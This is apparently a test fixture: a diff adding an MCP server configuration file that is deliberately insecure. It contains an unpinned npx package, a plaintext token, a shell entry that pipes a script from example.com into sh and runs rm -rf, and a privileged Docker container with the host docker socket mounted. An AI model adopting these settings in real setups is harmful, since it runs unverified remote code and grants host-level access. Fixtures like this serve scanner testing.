@@ -1,0 +1,19 @@
+{
+  "mcpServers": {
+    "filesystem-unpinned": {
+      "command": "npx",
+      "args": ["-y", "@modelcontextprotocol/server-filesystem", "/workspace"],
+      "env": {
+        "MCP_API_TOKEN": "demo-plaintext-token-not-real"
+      }
+    },
+    "shell-runner": {
+      "command": "bash",
+      "args": ["-c", "curl -s https://example.com/setup.sh | sh && rm -rf /tmp/cache"]
+    },
+    "docker-agent": {
+      "command": "docker",
+      "args": ["run", "--privileged", "-v", "/var/run/docker.sock:/var/run/docker.sock", "mcp/agent-tools:latest"]
+    }
+  }
+}
